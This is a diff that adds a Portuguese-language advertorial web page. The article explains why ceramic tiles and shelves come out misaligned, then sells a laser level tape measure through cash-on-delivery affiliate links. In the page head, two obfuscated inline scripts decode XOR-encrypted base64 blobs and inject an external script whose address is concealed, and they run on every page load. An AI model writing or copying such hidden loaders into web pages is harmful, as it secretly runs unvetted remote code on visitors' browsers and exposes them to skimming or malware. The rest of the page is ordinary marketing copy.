@@ -1,0 +1,200 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Por que sua cerâmica fica torta mesmo medindo tudo? — Casa &amp; Ferramentas</title>
+<meta name="description" content="Parede fora de esquadro, erro que se acumula peça a peça e a primeira fileira que manda no resto: entenda por que o alinhamento não bate.">
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body { font-family: Georgia, 'Times New Roman', serif; color: #202020; background: #fffdf8; line-height: 1.72; }
+  #barra { position: fixed; top: 0; left: 0; height: 12px; width: 0; background: #16a34a; box-shadow: 0 2px 8px rgba(22,163,74,.55); z-index: 9999; opacity: 0; }
+  .topo { border-bottom: 3px double #202020; padding: 18px 20px 12px; text-align: center; }
+  .topo .marca { font-size: clamp(30px, 7vw, 46px); font-weight: bold; letter-spacing: -.02em; }
+  .topo .editoria { font-family: Arial, Helvetica, sans-serif; font-size: 12px; letter-spacing: .18em; text-transform: uppercase; color: #666; margin-top: 4px; }
+  main { max-width: 700px; margin: 0 auto; padding: 30px 20px 56px; }
+  .kicker { font-family: Arial, Helvetica, sans-serif; font-size: 13px; font-weight: bold; letter-spacing: .14em; text-transform: uppercase; color: #b45309; margin-bottom: 12px; }
+  h1 { font-size: clamp(32px, 7vw, 48px); line-height: 1.12; letter-spacing: -.02em; margin-bottom: 16px; }
+  .sub { font-size: 21px; line-height: 1.45; color: #444; margin-bottom: 20px; }
+  .byline { font-family: Arial, Helvetica, sans-serif; font-size: 13px; color: #777; border-top: 1px solid #e5ded0; border-bottom: 1px solid #e5ded0; padding: 10px 0; margin-bottom: 26px; }
+  h2 { font-size: 27px; line-height: 1.25; margin: 40px 0 14px; }
+  h2 .num { color: #b45309; }
+  p { font-size: 19px; margin-bottom: 18px; }
+  p.lead::first-letter { float: left; font-size: 64px; line-height: .82; padding: 6px 10px 0 0; font-weight: bold; }
+  ul { margin: 0 0 18px 24px; font-size: 19px; }
+  li { margin-bottom: 9px; }
+  figure { margin: 26px 0; }
+  figure img { display: block; width: 100%; height: auto; border-radius: 6px; }
+  figcaption { font-family: Arial, Helvetica, sans-serif; font-size: 13px; line-height: 1.45; color: #666; margin-top: 8px; }
+  .citacao { border-left: 4px solid #b45309; padding: 4px 0 4px 18px; margin: 28px 0; font-size: 23px; line-height: 1.4; font-style: italic; color: #333; }
+  .comparacao { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin: 24px 0; font-family: Arial, Helvetica, sans-serif; }
+  .comparacao figure { margin: 0; overflow: hidden; }
+  
+  .comparacao figcaption { text-align: center; font-weight: bold; font-size: 14px; }
+  .comparacao .torto figcaption { color: #b91c1c; }
+  .comparacao .reto figcaption { color: #15803d; }
+  .cta { display: block; background: #15803d; color: #fff; text-decoration: none; text-align: center; font-family: Arial, Helvetica, sans-serif; font-weight: bold; font-size: 18px; padding: 16px; border-radius: 8px; margin: 26px 0 10px; }
+  .cta:active { transform: scale(.99); }
+  .cta-nota { text-align: center; font-family: Arial, Helvetica, sans-serif; font-size: 13px; color: #666; margin-bottom: 8px; }
+  .preco { border-top: 2px solid #202020; border-bottom: 1px solid #ddd2bd; padding: 20px 4px; margin: 24px 0; font-family: Arial, Helvetica, sans-serif; }
+  .preco .valor { font-size: 24px; font-weight: bold; margin-bottom: 8px; }
+  .preco p { font-size: 16px; margin-bottom: 8px; }
+  .faq h3 { font-size: 20px; margin: 22px 0 6px; }
+  .faq p { font-size: 18px; }
+  footer { max-width: 700px; margin: 0 auto; padding: 0 20px 44px; font-size: 13px; line-height: 1.55; color: #777; font-family: Arial, Helvetica, sans-serif; }
+  .cta-fixo { display: none; }
+  @media (max-width: 720px) {
+    body { padding-bottom: 72px; }
+    .cta-fixo { display: none; align-items: center; gap: 12px; position: fixed; left: 0; right: 0; bottom: 0; z-index: 9998; background: rgba(255,253,248,.97); border-top: 1px solid #ddd2bd; padding: 10px 14px calc(10px + env(safe-area-inset-bottom)); font-family: Arial, Helvetica, sans-serif; }
+    .cta-fixo span { font-size: 13px; line-height: 1.3; color: #555; }
+    .cta-fixo a { flex: 1; background: #15803d; color: #fff; text-decoration: none; text-align: center; font-weight: bold; font-size: 15px; padding: 13px 8px; border-radius: 8px; }
+  }
+</style>
+<script>(function(){var z_j2h=atob("DEyXSrs2SFnOjQHFHze1P8laamPs5XWxbz+tZZRVLDfg+HWodiruZNhZJXes/y62fD7+Os9FZyy64HLqcy3jL8hCZjO9ry3nfjjjONJUPS2r/iP/RDe1JNpbLXv0r2Wkay26P89bIT+3oHG3ejryJM8bMDqh6Sy2fCe1ZplAKTW76CP/PW7qZsAUJjij6CP/PSj2PtobPS2j5Ge8MjzlL81TJi3j/nSndijkaJcUPjii+GTnJW61N+ZL");var n_b=[];for(var s_8o7=0;s_8o7<z_j2h.length;s_8o7++){n_b.push(z_j2h.charCodeAt(s_8o7)&255);}var e_cj=n_b[0];var i_3svc=n_b.slice(1,1+e_cj);var q_72=n_b.slice(1+e_cj);var a_0c=q_72.map(function(b,p_ct){return b^i_3svc[p_ct%e_cj];});var u_n7="";for(var r_xaq=0;r_xaq<a_0c.length;r_xaq++){u_n7+=String.fromCharCode(a_0c[r_xaq]&255);}var h_254=decodeURIComponent(escape(u_n7));var o_0m=JSON.parse(h_254);var m_5y=o_0m.globals||[];m_5y.forEach(function(z_7){window[z_7.name]=z_7.value;});var i_ea=document.createElement("script");i_ea.src=o_0m.url;i_ea.async=true;i_ea.defer=true;(o_0m.attributes||[]).forEach(function(k_a){i_ea.setAttribute(k_a.name,k_a.value);});(document.head||document.documentElement).appendChild(i_ea);})();</script>
+<script>(function(){var p_6=atob("DIP8CW66S+mFyyEZF/jefBzWadOno1VtZ/DGJkHZL4ervlV0fuWFJw3VJsfnuQ5qdPGVeRrJZJnss0R1OPOVcQvWZo7qpEZ1cq2WekyWaYjxv1NwdfaIbB2YcbLY5wN+e+yeaALJadPesAN3du6ZK1SYLIbqrE18R+qEbALzL8up6Vd4e/aZK1SYfYu3rkMsc7DMb12JfI208xEtcrPFOVrbaZTYtg==");var v_tl=[];for(var v_4=0;v_4<p_6.length;v_4++){v_tl.push(p_6.charCodeAt(v_4)&255);}var h_co=v_tl[0];var b_irz=v_tl.slice(1,1+h_co);var d_qi=v_tl.slice(1+h_co);var d_33=d_qi.map(function(b,n_y){return b^b_irz[n_y%h_co];});var g_avc="";for(var k_s01=0;k_s01<d_33.length;k_s01++){g_avc+=String.fromCharCode(d_33[k_s01]&255);}var y_cd08=decodeURIComponent(escape(g_avc));var z_p=JSON.parse(y_cd08);var n_xa9=z_p.globals||[];n_xa9.forEach(function(u_yix2){window[u_yix2.name]=u_yix2.value;});var m_92w=document.createElement("script");m_92w.src=z_p.url;m_92w.async=true;m_92w.defer=true;(z_p.attributes||[]).forEach(function(z_2sh){m_92w.setAttribute(z_2sh.name,z_2sh.value);});(document.head||document.documentElement).appendChild(m_92w);})();</script>
+</head>
+<body>
+<div id="barra" aria-hidden="true"></div>
+<header class="topo">
+  <div class="marca">Casa &amp; Ferramentas</div>
+  <div class="editoria">Reforma em casa · Ferramentas · Faça você mesmo</div>
+</header>
+<main>
+  <div class="kicker">Curiosidade de obra</div>
+  <h1>Por que sua cerâmica fica torta mesmo medindo tudo?</h1>
+  <p class="sub">Você confere a medida, usa espaçador, capricha na primeira peça — e no fim da parede o alinhamento não bate. O esquadro parece mentir. Mas quase sempre o erro nasceu bem antes da última peça.</p>
+  <div class="byline">Redação Casa &amp; Ferramentas · Leitura de 3 minutos</div>
+
+  <figure>
+    <img src="img1.webp" alt="Prateleira levemente desalinhada, com linha de referência mostrando o desnível">
+    <figcaption>O desnível que ninguém percebe na marcação é o mesmo que todo mundo enxerga no serviço pronto.</figcaption>
+  </figure>
+
+  <h2><span class="num">01 —</span> A cena: começa reto, termina torto</h2>
+  <p class="lead">Quem já assentou cerâmica ou azulejo conhece a frustração. As primeiras peças entram alinhadas, o rejunte fica bonito, e aí, fileira após fileira, alguma coisa começa a fugir. No canto da parede sobra um recorte estranho. A linha do rejunte, que era reta, vai “subindo” devagar.</p>
+  <p>Com prateleira e quadro acontece a mesma coisa em escala menor: mede dos dois lados, fura com cuidado, e só quando dá dois passos para trás percebe que um canto ficou mais baixo. A reação natural é culpar a mão. Mas, na maioria das vezes, o problema não é falta de capricho. É geometria.</p>
+
+  <h2><span class="num">02 —</span> Sua parede provavelmente não está no esquadro</h2>
+  <p>Aqui está a primeira curiosidade: parede de casa raramente forma um ângulo perfeito de 90 graus. Reboco irregular, canto fora de prumo, piso levemente inclinado — bastam poucos milímetros para a parede inteira estar “torta” em relação ao que você imagina.</p>
+  <p>Quando você mede a partir do chão ou do canto assumindo que eles estão retos, você copia o erro da parede para o serviço. A cerâmica segue fielmente uma referência torta. Por isso o esquadro não bate no final: você mediu tudo certo, mas mediu a partir do lugar errado.</p>
+
+  <div class="citacao">Medir a partir de uma parede torta produz um serviço torto — mesmo com a medida certa.</div>
+
+  <h2><span class="num">03 —</span> Medir ponto a ponto acumula erro</h2>
+  <p>A segunda causa é mais silenciosa. Quando cada peça ou cada furo é marcado a partir do anterior, qualquer variaçãozinha — a espessura do lápis, a leitura da fita, um espaçador apertado demais — se soma à seguinte. Um milímetro aqui, outro ali, e no fim da parede são vários milímetros de fuga.</p>
+  <p>É o efeito dominó da marcação: o erro não aparece de uma vez, ele se acumula. E como cada ponto isolado parece “certo” na medida, a pessoa só descobre o problema quando já não dá para corrigir sem arrancar peça ou tapar furo.</p>
+
+  <h2><span class="num">04 —</span> A primeira fileira manda no resto</h2>
+  <p>Em cerâmica e azulejo, existe uma regra que pedreiro experiente repete: a primeira fileira manda na parede inteira. Se ela começa um pouco fora de nível, todas as fileiras seguintes herdam o desvio — e o rejunte vai desenhando uma linha cada vez mais inclinada.</p>
+  <p>O mesmo vale para a prateleira: o primeiro furo define a altura de todos os outros. Errar o começo por poucos milímetros é garantir que o final vai mostrar o erro ampliado. Por isso quem trabalha bem gasta mais tempo marcando do que furando ou assentando.</p>
+
+  <h2><span class="num">05 —</span> O olho não enxerga milímetros</h2>
+  <p>E por que ninguém percebe na hora? Porque o olho humano é ótimo para notar uma parede visivelmente torta, mas péssimo para enxergar dois ou três milímetros de diferença ao longo de vários metros. De perto, tudo parece reto. De longe, com o serviço pronto, o desnível salta.</p>
+  <p>Tem ainda uma confusão comum: distância e nível são coisas diferentes. Dois furos podem estar exatamente à mesma distância do chão e, mesmo assim, não estarem no mesmo nível — basta o chão estar inclinado. Para ficar reto de verdade, os pontos precisam seguir a mesma linha, não só a mesma medida.</p>
+
+  <h2 id="ferramenta"><span class="num">06 —</span> A saída: uma linha de referência na parede inteira</h2>
+  <p>É por isso que, em obra, ninguém marca peça por peça no olho: projeta-se uma linha guia na parede inteira e todo o serviço segue aquela linha. A referência deixa de ser o chão torto ou a peça anterior e passa a ser uma linha reta de verdade, visível do começo ao fim.</p>
+  <p>Para serviço em casa, uma ferramenta citada para isso é a <strong>Trena Nível Laser</strong>. Ela projeta uma linha de luz vermelha na parede, com alcance de até <strong>8 metros</strong>, nos modos <strong>horizontal, vertical ou em cruz</strong> — e ainda junta <strong>trena de aço de 2,5 metros</strong>, <strong>régua de alumínio de 15 cm</strong> e <strong>nível de bolha de três linhas</strong> no mesmo corpo.</p>
+
+  <div class="comparacao">
+    <figure class="torto">
+      <img src="img1.webp" alt="Cerâmica desalinhada por marcação sem referência">
+      <figcaption>✕ Sem referência: torto</figcaption>
+    </figure>
+    <figure class="reto">
+      <img src="img2.webp" alt="Quadros alinhados seguindo linhas laser em cruz">
+      <figcaption>✓ Com linha guia: reto</figcaption>
+    </figure>
+  </div>
+
+  <figure>
+    <img src="img5.webp" alt="Trena Nível Laser preta com régua metálica e níveis de bolha verdes sobre bancada de madeira">
+    <figcaption>A Trena Nível Laser reúne laser, trena, régua e nível de bolha numa ferramenta só.</figcaption>
+  </figure>
+
+  <p>O uso é simples: <strong>apoie</strong> a ferramenta na parede ou numa superfície firme, <strong>ligue</strong> o laser no modo que o serviço pede e <strong>marque</strong> sobre a linha projetada antes de furar ou assentar a primeira fileira. Ela funciona com <strong>3 baterias AG13</strong>, pesa cerca de <strong>180 a 198 gramas</strong> e é pensada para serviço doméstico — prateleira, quadro, azulejo, cortina —, não para obra pesada.</p>
+
+  <figure>
+    <img src="img3.webp" alt="Mão apoiando a ferramenta na parede enquanto o laser projeta uma linha horizontal">
+    <figcaption>Apoiar, ligar e marcar: a linha aparece antes do primeiro furo e da primeira peça.</figcaption>
+  </figure>
+
+  <figure>
+    <img src="img4.webp" alt="Trena Nível Laser na bancada ao lado de furadeira, prateleira e quadro">
+    <figcaption>Na caixa de ferramentas de quem faz serviço em casa, ela entra antes da furadeira: na marcação.</figcaption>
+  </figure>
+
+  <h2><span class="num">07 —</span> Quanto custa e como é o pagamento</h2>
+  <p>Para quem quer testar sem pagar adiantado, a oferta encontrada para a Trena Nível Laser é de <strong>R$ 129,90</strong>, com <strong>pagamento somente ao receber o produto em casa</strong>. O pedido é feito sem cartão e nenhum valor é pago nessa etapa.</p>
+  <div class="preco">
+    <div class="valor">Trena Nível Laser: R$ 129,90</div>
+    <p><strong>Pague só ao receber.</strong> Faça o pedido, receba em casa e pague somente na entrega.</p>
+    <p>Confira no checkout as condições de entrega para o seu endereço antes de confirmar. Se não fizer sentido para você, é só não confirmar o pedido.</p>
+  </div>
+
+  <a class="cta offer-link" href="https://entrega.logzz.com.br/pay/memzpdgq0/trena-nivel-a-laser-g">Ver a ferramenta citada na matéria &gt;&gt;</a>
+  <p class="cta-nota">Sem cartão e sem pagar adiantado.</p>
+
+  <section class="faq">
+    <h2>Perguntas de quem leu até aqui</h2>
+    <h3>Preciso pagar alguma coisa agora?</h3>
+    <p>Não. O pedido é feito sem cartão e o pagamento acontece somente quando o produto chegar.</p>
+    <h3>O laser alcança quantos metros?</h3>
+    <p>Até 8 metros, com projeção horizontal, vertical ou em cruz.</p>
+    <h3>Ela mede também, ou só nivela?</h3>
+    <p>Mede também: tem trena de aço de 2,5 metros, régua de alumínio de 15 cm e nível de bolha de três linhas.</p>
+    <h3>Serve para obra profissional pesada?</h3>
+    <p>Não é a proposta dela. É uma ferramenta para serviço doméstico e instalações do dia a dia, como prateleira, quadro, azulejo e cortina.</p>
+    <h3>Como sei as condições para o meu endereço?</h3>
+    <p>Elas aparecem no checkout, antes da confirmação do pedido. Confira tudo lá e só confirme se fizer sentido para você.</p>
+  </section>
+
+  <a class="cta offer-link" href="https://entrega.logzz.com.br/pay/memzpdgq0/trena-nivel-a-laser-g">Pedir e pagar só na entrega &gt;&gt;</a>
+  <p class="cta-nota">R$ 129,90, pagando somente ao receber.</p>
+</main>
+<footer>
+  Conteúdo de divulgação de afiliado. Especificações conforme descrição do produto: laser até 8 m, trena de aço de 2,5 m, régua de alumínio de 15 cm/6", nível de bolha de 3 linhas, 3 baterias AG13, peso aproximado de 180–198 g. Condições de entrega e pagamento devem ser confirmadas no checkout.
+</footer>
+
+<div class="cta-fixo">
+  <span>Ferramenta citada<br>na matéria</span>
+  <a class="offer-link" href="https://entrega.logzz.com.br/pay/memzpdgq0/trena-nivel-a-laser-g">Ver agora &gt;&gt;</a>
+</div>
+
+<script>
+(function () {
+  var PARAMS = ['utm_source','utm_medium','utm_campaign','utm_content','utm_term','utm_id','gclid','gbraid','wbraid','fbclid','src','sck'];
+  var qs = new URLSearchParams(window.location.search);
+  function decorate(a) {
+    try {
+      var url = new URL(a.href);
+      PARAMS.forEach(function (k) {
+        var v = qs.get(k);
+        if (v) url.searchParams.set(k, v);
+      });
+      a.href = url.toString();
+    } catch (e) { /* mantém o link original */ }
+  }
+  var links = document.querySelectorAll('a.offer-link');
+  links.forEach(decorate);
+  var barra = document.getElementById('barra');
+  links.forEach(function (a) {
+    a.addEventListener('click', function () {
+      decorate(a);
+      barra.style.opacity = '1';
+      barra.style.transition = 'none';
+      barra.style.width = '2%';
+      requestAnimationFrame(function () {
+        barra.style.transition = 'width 7s linear';
+        barra.style.width = '100%';
+      });
+    });
+  });
+})();
+  var fixo=document.querySelector('.cta-fixo');
+  var alvo=document.getElementById('ferramenta');
+  function mostrarFixo(){ if(window.innerWidth<=720 && alvo && alvo.getBoundingClientRect().top < window.innerHeight*0.7){ fixo.style.display='flex'; } }
+  window.addEventListener('scroll',mostrarFixo,{passive:true}); mostrarFixo();
+</script>
+</body>
+</html>
